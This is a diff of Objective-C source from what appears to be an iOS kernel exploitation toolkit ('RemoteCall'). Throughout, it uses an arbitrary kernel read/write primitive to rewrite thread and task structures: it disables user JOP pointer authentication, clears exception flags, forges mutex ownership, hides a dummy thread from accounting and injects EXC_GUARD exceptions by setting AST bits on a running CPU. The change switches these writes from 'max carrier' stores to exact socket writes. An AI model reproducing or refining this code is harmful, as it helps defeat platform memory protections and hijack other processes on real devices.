@@ -4,7 +4,6 @@
 #import "krw_private.h"
 #import "rc_compat.h"
 #import "demo_target.h"
-#import "bulk_session_lease.h"
 #import <mach/mach.h>
 #import <mach/mach_port.h>
 #import <pthread.h>
@@ -240,13 +239,8 @@ static uint32_t rc32_safe(uint64_t va)
 // KERN_SUCCESS with NO_PTRAUTH and no authentication, which is exactly what
 // a RemoteCall park/reply needs.
 //
-// The write goes through the H12 max carrier, whose value must have both
-// 32-bit lanes nonzero (a 0x17 value with a zero high lane was rejected,
-// leaving the target unchanged, while the same qword with a nonzero high
-// lane stored).  The high lane of the qword at thread+0x100 is the four
-// padding bytes before machine.contextData; setting it to 1 is never read
-// and makes the value acceptable.  This is a direct max store (no transient
-// zero), so a rejected write leaves the thread untouched.
+// The socket writes the complete 8-byte word. Preserve the adjacent padding
+// and change only ARM_MACHINE_THREAD_DISABLE_USER_JOP.
 static BOOL rc_target_disable_user_jop(uint64_t thread)
 {
     if (!rc_kptr_ok(thread)) return NO;
@@ -262,15 +256,13 @@ static BOOL rc_target_disable_user_jop(uint64_t thread)
         NSLog(@"[rc] jop: already disabled");
         return YES;
     }
-    uint64_t desired = (1ULL << 32) |
-        (uint64_t)(flags | RC_ARM_MACHINE_THREAD_DISABLE_USER_JOP);
-    int r = krw_kmax64(thread + RC_THREAD_MACHINE_FLAGS, desired);
+    uint64_t desired = q | RC_ARM_MACHINE_THREAD_DISABLE_USER_JOP;
+    int r = krw_kwrite64_exact(thread + RC_THREAD_MACHINE_FLAGS, desired);
     uint64_t q2 = 0;
     BOOL readOK = rc_read_safe(thread + RC_THREAD_MACHINE_FLAGS, &q2, 8);
     uint32_t flags2 = (uint32_t)q2;
-    BOOL ok = (r == 0) && readOK &&
-        (flags2 & RC_ARM_MACHINE_THREAD_DISABLE_USER_JOP);
-    NSLog(@"[rc] jop: kmax r=%d flags_now=%#x pad_now=%#x ok=%d", r, flags2,
+    BOOL ok = (r == 0) && readOK && q2 == desired;
+    NSLog(@"[rc] jop: write r=%d flags_now=%#x pad_now=%#x ok=%d", r, flags2,
           readOK ? (uint32_t)(q2 >> 32) : 0, ok);
     return ok;
 }
@@ -283,13 +275,8 @@ static BOOL rc_target_disable_user_jop(uint64_t thread)
 // also holds wake_active/at_safe_point/sched_saved_run_weight, all of which
 // are transient scheduling state of a thread blocked on a port.
 //
-// The native zero graph on this H12 device republishes parser residue
-// instead of zero (observed 0x1c01a at this address), so a plain zero64 is
-// not an exact clear.  write64ExactAtAddress(addr, 0) takes the H12 direct
-// zero branch and stores zero through the prepared exact-scratch graph.
-// After a true zero, a max store of [padding=1][options] is exact under
-// either a 64-bit or per-lane carrier.  We only require the bit to be clear
-// before replying; restoring the other option bits is best effort.
+// The target is parked while this runs. The socket preserves every adjacent
+// option bit and clears only TH_IN_MACH_EXCEPTION.
 static BOOL rc_target_clear_in_mach_exception(uint64_t thread)
 {
     if (!rc_kptr_ok(thread)) return NO;
@@ -299,21 +286,14 @@ static BOOL rc_target_clear_in_mach_exception(uint64_t thread)
         return NO;
     }
     if (!(q & RC_TH_IN_MACH_EXCEPTION)) return YES;
-    uint64_t desiredOptions = q & 0xffffULL & ~(uint64_t)RC_TH_IN_MACH_EXCEPTION;
-    int r0 = krw_kwrite64_exact(thread + RC_THREAD_OPTIONS, 0);
-    uint64_t q1 = 0;
-    BOOL read1 = rc_read_safe(thread + RC_THREAD_OPTIONS, &q1, 8);
-    if (r0 != 0 || !read1 || (q1 & RC_TH_IN_MACH_EXCEPTION)) {
-        NSLog(@"[rc] tss: exact zero failed q=%#llx r=%d now=%#llx", q, r0, q1);
-        return NO;
-    }
-    int r1 = krw_kmax64(thread + RC_THREAD_OPTIONS,
-                        (1ULL << 32) | desiredOptions);
-    uint64_t q2 = 0;
-    BOOL read2 = rc_read_safe(thread + RC_THREAD_OPTIONS, &q2, 8);
-    BOOL ok = read2 && !(q2 & RC_TH_IN_MACH_EXCEPTION);
-    NSLog(@"[rc] tss: options %#llx zero r=%d -> %#llx max r=%d -> %#llx "
-          "want=%#llx ok=%d", q, r0, q1, r1, q2, desiredOptions, ok);
+    uint64_t desired = q & ~(uint64_t)RC_TH_IN_MACH_EXCEPTION;
+    int status = krw_kwrite64_exact(thread + RC_THREAD_OPTIONS, desired);
+    uint64_t readback = 0;
+    BOOL readOK = rc_read_safe(
+        thread + RC_THREAD_OPTIONS, &readback, sizeof(readback));
+    BOOL ok = status == KRWStatusOK && readOK && readback == desired;
+    NSLog(@"[rc] tss: options %#llx write=%d -> %#llx ok=%d",
+          q, status, readback, ok);
     return ok;
 }
 
@@ -600,7 +580,8 @@ static BOOL rc_hide_dummy_from_accounting(uint64_t thread)
     for (unsigned attempt = 0; attempt < 4; ++attempt) {
         uint64_t options = rc64_safe(address);
         if (options & RC_TH_OPT_IDLE_THREAD) return YES;
-        int status = krw_kmax64(address, options | RC_TH_OPT_IDLE_THREAD);
+        int status = krw_kwrite64_exact(
+            address, options | RC_TH_OPT_IDLE_THREAD);
         uint64_t readback = rc64_safe(address);
         NSLog(@"[rc] install: dummy idle r=%d options=%#llx", status,
               readback);
@@ -731,24 +712,13 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro,
     NSLog(@"[rc] install: dedicated owner ctid=%u", ownerCtid);
 
     // --- arm the block: dummy mutex looks owned by our live thread ---------
-    int mr = krw_kmax64(dummyThread + RC_THREAD_MUTEX_DATA, (uint64_t)ownerCtid);
+    int mr = krw_kwrite64_exact(
+        dummyThread + RC_THREAD_MUTEX_DATA, (uint64_t)ownerCtid);
     uint32_t mutexNow = rc32_safe(dummyThread + RC_THREAD_MUTEX_DATA);
     NSLog(@"[rc] install: block write r=%d mutex=%#x", mr, mutexNow);
     if (mr != 0 || mutexNow != ownerCtid) {
         rc_mutex_wake_cancel(wake);
         pthread_cancel(callPt);
-        return NO;
-    }
-
-    // The atomic owner store needs the ANE bulk session. No waiter exists yet.
-    // Restore the stable socket carrier before resuming the syscall thread so
-    // every time-critical stack read, retarget store, and unlock is fast.
-    NSString *sessionError = nil;
-    if (!RCBulkSessionEnd(&sessionError)) {
-        krw_kwrite64_exact(dummyThread + RC_THREAD_MUTEX_DATA, 0);
-        rc_mutex_wake_cancel(wake);
-        pthread_cancel(callPt);
-        NSLog(@"[rc] install: socket transition failed: %@", sessionError);
         return NO;
     }
 
@@ -761,7 +731,6 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro,
         krw_kwritebuf(dummyThread + RC_THREAD_MUTEX_DATA, &clear, 8);
         rc_mutex_wake_cancel(wake);
         pthread_cancel(callPt);
-        RCBulkSessionBegin(NULL);
         return NO;
     }
     usleep(550000);
@@ -873,11 +842,6 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro,
               installed);
     }
     if (g_rcSessionUnsafe) return NO;
-    sessionError = nil;
-    if (!RCBulkSessionBegin(&sessionError)) {
-        NSLog(@"[rc] install: bulk session restore failed: %@", sessionError);
-        installed = NO;
-    }
     return installed;
 }
 
@@ -915,11 +879,9 @@ static BOOL rc_inject_guard(uint64_t thread, uint64_t task)
     uint32_t guard = (uint32_t)(q >> 32);
     NSLog(@"[rc] guard: task exc_guard=%#x q=%#llx", guard, q);
     if (!(guard & RC_TASK_EXC_GUARD_MP_DELIVER)) {
-        // Set MP_DELIVER with an atomic unsigned-max qword store: adding a
-        // bit only increases the value, so no transient zero is needed and
-        // the neighbouring 32-bit field is preserved exactly.
+        // Preserve the neighboring 32-bit field and set only MP_DELIVER.
         uint64_t nq = q | ((uint64_t)RC_TASK_EXC_GUARD_MP_DELIVER << 32);
-        int r = krw_kmax64(task + RC_TASK_EXC_GUARD - 4, nq);
+        int r = krw_kwrite64_exact(task + RC_TASK_EXC_GUARD - 4, nq);
         uint32_t now = rc32_safe(task + RC_TASK_EXC_GUARD);
         NSLog(@"[rc] guard: exc_guard set-deliver r=%d now=%#x", r, now);
         if (r != 0 || !(now & RC_TASK_EXC_GUARD_MP_DELIVER)) return NO;
@@ -933,15 +895,10 @@ static BOOL rc_inject_guard(uint64_t thread, uint64_t task)
     // value, so an atomic max stores it without touching the field at 0x420.
     int wc = krw_kwritebuf(thread + RC_THREAD_EXC_CODE, &code, 8);
     int ws = krw_kwritebuf(thread + RC_THREAD_EXC_SUBCODE, &(uint64_t){0}, 8);
-    // os_reason (low32) + exception_type (high32).  The H12 max carrier
-    // rejects a value whose high plane is zero (the writebuf os_reason write
-    // failed with the gate left at OS_REASON_INVALID, so mach_exception_ast
-    // silently dropped the guard).  Write both planes nonzero through the
-    // max carrier: os_reason=OS_REASON_GUARD, exception_type=EXC_GUARD, the
-    // same pair thread_guard_violation uses.
+    // Write os_reason and exception_type as one complete socket word.
     uint64_t osType = ((uint64_t)RC_EXC_GUARD_TYPE << 32) |
                       (uint64_t)RC_OS_REASON_GUARD;
-    int wo = krw_kmax64(thread + RC_THREAD_EXC_OSREASON, osType);
+    int wo = krw_kwrite64_exact(thread + RC_THREAD_EXC_OSREASON, osType);
     NSLog(@"[rc] guard: info w=%d/%d/%d reason=%u type=%u code=%#llx sub=%#llx",
           wc, ws, wo, rc32_safe(thread + RC_THREAD_EXC_OSREASON),
           rc32_safe(thread + RC_THREAD_EXC_OSREASON + 4),
@@ -950,17 +907,12 @@ static BOOL rc_inject_guard(uint64_t thread, uint64_t task)
     // Set AST_MACH_EXCEPTION on the thread and propagate it to the live CPU's
     // pending mask. Without the CPU kick, a userspace-spinning thread does not
     // run ast_taken and does not deliver the guard.
-    // Atomic unsigned-max on the qword below ast / pending_ast: ORing in the
-    // high half only ever increases the value, so the carrier stores it
-    // without a transient zero of the neighbouring active/ipc_active bits
-    // (a forced zero+max there could make exception_deliver drop the guard).
+    // The target can consume these AST bits immediately. Use the socket's
+    // no-readback store so verification does not race that consumption.
     uint64_t astQ = rc64_safe(thread + RC_THREAD_AST - 4);
     uint64_t astNq = astQ | ((uint64_t)RC_AST_MACH_EXCEPTION << 32);
-    // Atomic unsigned-max qword OR: the astcarrier test proved this lands a
-    // high-half-only change (q=0x6003000000 -> 0x106003000000) without a
-    // transient zero and without a read-back that races the target's own
-    // AST consumption (the exact/writebuf route fails verification there).
-    int r = krw_kmax64(thread + RC_THREAD_AST - 4, astNq);
+    int r = krw_kwrite64_exact_noreadback(
+        thread + RC_THREAD_AST - 4, astNq);
     BOOL kicked = NO;
     uint64_t cpuData = 0, pendQ = 0, pendNq = 0;
     uint32_t activeThread = 0, pendingAST = 0;
@@ -970,7 +922,8 @@ static BOOL rc_inject_guard(uint64_t thread, uint64_t task)
         pending = (uint32_t)(pendQ >> 32);
         pendingNew = pending | RC_AST_MACH_EXCEPTION;
         pendNq = pendQ | ((uint64_t)RC_AST_MACH_EXCEPTION << 32);
-        int pr = krw_kmax64(cpuData + pendingAST - 4, pendNq);
+        int pr = krw_kwrite64_exact_noreadback(
+            cpuData + pendingAST - 4, pendNq);
         kicked = (pr == 0);
     }
     (void)pendingNew;
